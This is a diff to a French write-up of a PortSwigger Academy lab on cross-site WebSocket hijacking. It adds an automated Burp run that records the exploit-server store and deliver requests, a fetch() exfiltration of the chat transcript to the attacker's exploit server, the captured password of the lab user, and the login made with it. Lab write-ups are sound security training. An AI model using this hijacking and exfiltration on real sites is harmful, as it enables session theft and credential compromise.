@@ -163,4 +163,19 @@ To solve the lab, use the exploit server to host an HTML/JavaScript payload that
 8. Cliquer Deliver exploit to victim. La victime (bot authentifié) charge la page, son navigateur ouvre la WS vers `/chat` et le cookie `session=` part avec le handshake cross-site : c'est tout le mécanisme du CSWSH. Le serveur rejoue tout le transcript, chaque message est pushé vers `/log` de l'exploit server.
 9. Ouvrir Access log de l'exploit server. Chercher les lignes `GET /log?msg=...`. Décoder l'URL-encode (dans Burp : Decoder, ou clic droit > Convert selection > URL > URL-decode).
 10. Dans le transcript décodé, un message contient les identifiants de carlos (le bot support fait rappeler à l'utilisateur son nom d'utilisateur et son mot de passe au début du chat, c'est la mécanique du lab).
-11. Aller sur `/login`, s'authentifier avec `carlos` + le mot de passe trouvé. Le lab passe en Solved.ùm:*l;p
+11. Aller sur `/login`, s'authentifier avec `carlos` + le mot de passe trouvé. Le lab passe en Solved.
+**Run réel (automatisé via MCP Burp, 2026-12-07)**
+- Lab host : `0a1a003603a170f9808e035a00f10096.web-security-academy.net`
+- Exploit server : `exploit-0a5f005a036370e48007026501060099.exploit-server.net`
+- Chemin stocké : `/exploit`, exfil vers `/exfil?msg=...` sur le même host.
+- POST d'enregistrement : `urlIsHttps=on&responseFile=%2Fexploit&responseHead=HTTP%2F1.1+200+OK%0A...&responseBody=<payload+URL-encoded>&formAction=STORE` puis même payload avec `formAction=DELIVER_TO_VICTIM`.
+- Délai bot observé : ~2 min entre `DELIVER_TO_VICTIM` et l'arrivée des GET `/exfil?msg=...` (IP interne `10.0.3.112`).
+- Transcript exfiltré, ligne clé :
+```
+{"user":"Hal Pline","content":"No problem carlos, it&apos;s ya83cgmzv88q5c2y1fvl"}
+```
+- Login `POST /login` avec `username=carlos&password=ya83cgmzv88q5c2y1fvl&csrf=<token>` → 302 vers `/my-account?id=carlos`, bannière passe à `is-solved`.
+**Gotchas vus sur ce run**
+- Le bot ne vient pas immédiatement après le POST `DELIVER_TO_VICTIM`. Prévoir une attente d'au moins 60-120s avant de râler sur l'access log. Si tu spam DELIVER en moins de 10s, la file de delivery peut se collapse.
+- Le bot exécute bien `fetch()` même vers un chemin inexistant (404) : seul le fait que la requête soit loggée compte pour l'exfil. Pas besoin d'un endpoint réel.
+- Si l'exploit server renvoyait HTTP au lieu d'HTTPS (checkbox `urlIsHttps` décochée), le `fetch()` planterait en mixed content depuis la page servie par un domaine HTTPS. Garder HTTPS partout.
